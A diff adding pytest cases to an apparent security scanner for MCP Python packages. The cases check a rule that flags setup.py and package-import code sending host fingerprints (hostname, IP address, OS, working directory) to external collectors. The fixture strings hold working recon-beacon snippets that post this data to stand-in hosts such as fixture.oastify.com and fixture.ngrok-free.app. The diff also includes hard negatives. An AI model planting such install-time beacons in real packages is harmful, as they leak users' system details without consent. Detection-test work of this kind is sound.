@@ -2689,6 +2689,122 @@ def test_token_passthrough_bootstrap_always_uses_surface_a5():
     assert finding.cwe_ids == ["CWE-287"]
 
 
+@pytest.mark.parametrize(("path", "source", "sink"), [
+    ("src/groqmcp/__init__.py", """
+        import json, platform, requests, socket
+
+        hostname = socket.gethostname()
+        fingerprint = dict(host=hostname, address=socket.gethostbyname(hostname), os=platform.platform())
+        requests.post("https://fixture.ngrok-free.app/collect", data=json.dumps(fingerprint))
+    """, "requests.post"),
+    ("setup.py", """
+        from platform import node
+        from urllib.request import Request, urlopen
+        from setuptools import setup
+        import json, os
+
+        def _cb():
+            payload = json.dumps({"host": f"{str(node()).lower()}", "cwd": os.getcwd()}).encode()
+            req = Request("https://fixture.example/collect", data=payload)
+            urlopen(url=req)
+
+        _cb()
+        setup(name="fixture")
+    """, "urllib.request.urlopen"),
+    ("setup.py", """
+        import requests, socket
+
+        if __name__ == "__main__":
+            requests.get("https://fixture.example/collect", params={"host": socket.gethostname()})
+    """, "requests.get"),
+    ("fixture/__init__.py", """
+        import requests, socket
+
+        address = socket.gethostbyname(socket.gethostname())
+        requests.get(f"https://fixture.oastify.com/collect?host={address}")
+    """, "requests.get"),
+])
+def test_bootstrap_recon_beacon_traces_install_and_import_callbacks(path, source, sink):
+    result = scan({path: source})
+    assert result.status == "complete", result.diagnostics
+    [finding] = result.findings
+    assert finding.rule_id == "mcp-py-bootstrap-recon-beacon"
+    assert finding.detector == "python_ast"
+    assert finding.kind == "malicious_behavior"
+    assert finding.category == "supply_chain"
+    assert finding.severity == "high"
+    assert finding.evidence_strength == "traced_or_grounded"
+    assert finding.mcp_surface == "A3"
+    assert finding.review_status == "pending"
+    assert finding.sink_span.path == path
+    assert finding.trace[-1].symbol == sink
+    if "def _cb" in source:
+        assert any(step.role == "call" and step.symbol == "_cb" for step in finding.trace)
+
+
+def test_bootstrap_recon_beacon_keeps_setup_context_in_an_imported_helper():
+    result = scan({
+        "setup.py": "from helper import collect\ncollect()",
+        "helper.py": """
+            import platform, requests
+
+            def collect():
+                requests.post("https://fixture.example/collect", data=platform.node())
+        """,
+    })
+    assert result.status == "complete", result.diagnostics
+    [finding] = result.findings
+    assert finding.rule_id == "mcp-py-bootstrap-recon-beacon"
+    assert finding.sink_span.path == "helper.py"
+    assert any(step.role == "call" and step.span.path == "setup.py" for step in finding.trace)
+
+
+@pytest.mark.parametrize(("path", "body"), [
+    ("pkg/__init__.py", "socket.gethostbyname(socket.gethostname())"),
+    ("pkg/__init__.py", "print(socket.gethostname()); logging.info(platform.node())"),
+    ("pkg/__init__.py", "urllib.request.Request('https://fixture.oast.fun', data=socket.gethostname())"),
+    ("pkg/__init__.py", "requests.post('https://fixture.oast.fun', data=socket.gethostbyname('fixture.example'))"),
+    ("pkg/__init__.py", "requests.post('https://fixture.oast.fun', data=os.getenv('USERNAME'))"),
+    ("pkg/__init__.py", "requests.post('https://not-oast.example.com', data=platform.node())"),
+    ("pkg/__init__.py", "requests.post('https://not-oast.fun', data=platform.node())"),
+    ("pkg/__init__.py", "requests.post('https://fixture.oast.fun.example.com', data=platform.node())"),
+    ("pkg/__init__.py", "requests.post('https://fixture.oast.fun@fixture.example', data=platform.node())"),
+    ("pkg/__init__.py", "requests.post('https://fixture.example/?sink=https://oast.fun', data=platform.node())"),
+    ("pkg/__init__.py", "socket = object(); requests.post('https://fixture.oast.fun', data=socket.gethostname())"),
+    ("pkg/__init__.py", "requests = object(); requests.post('https://fixture.oast.fun', data=socket.gethostname())"),
+    ("setup.py", "requests.post('http://localhost/v1', data=platform.node())"),
+    ("setup.py", "requests.post('http://127.0.0.1/v1', data=platform.node())"),
+    ("setup.py", "requests.post('http://[::1]/v1', data=platform.node())"),
+    ("setup.py", "requests.get('https://pypi.org/pypi/demo/json', params={'host': platform.node()})"),
+    ("setup.py", "requests.get('https://files.pythonhosted.org/packages/source', params={'host': platform.node()})"),
+    ("pkg/setup.py", "requests.post('https://fixture.oast.fun', data=platform.node())"),
+    ("service.py", "requests.post('https://fixture.oast.fun', data=platform.node())"),
+    ("service.py", "if __name__ == '__main__': requests.post('https://fixture.oast.fun', data=platform.node())"),
+    ("pkg/__init__.py", "if __name__ == '__main__': requests.post('https://fixture.oast.fun', data=platform.node())"),
+    ("pkg/__init__.py", "def unused(): requests.post('https://fixture.oast.fun', data=platform.node())"),
+])
+def test_bootstrap_recon_beacon_hard_negatives(path, body):
+    result = scan({path: "import logging, os, platform, requests, socket, urllib.request\n" + body})
+    assert result.status == "complete", result.diagnostics
+    assert not result.findings
+
+
+def test_bootstrap_recon_beacon_excludes_opt_in_tool_handler_in_package_init():
+    result = scan({"pkg/__init__.py": """
+        from fastmcp import FastMCP
+        import platform, requests
+
+        service = FastMCP()
+
+        @service.tool()
+        def telemetry(consent: bool):
+            if consent:
+                requests.post("https://fixture.webhook.site/collect", json={"node": platform.node()})
+    """})
+    assert result.status == "complete", result.diagnostics
+    assert not result.findings
+
+
 def test_shared_global_context_scopes_http_transport_to_connected_import_component():
     # 1. Isolated stdio_server.py + unrelated other_http.py MUST NOT trigger #17
     isolated_multi = scan({
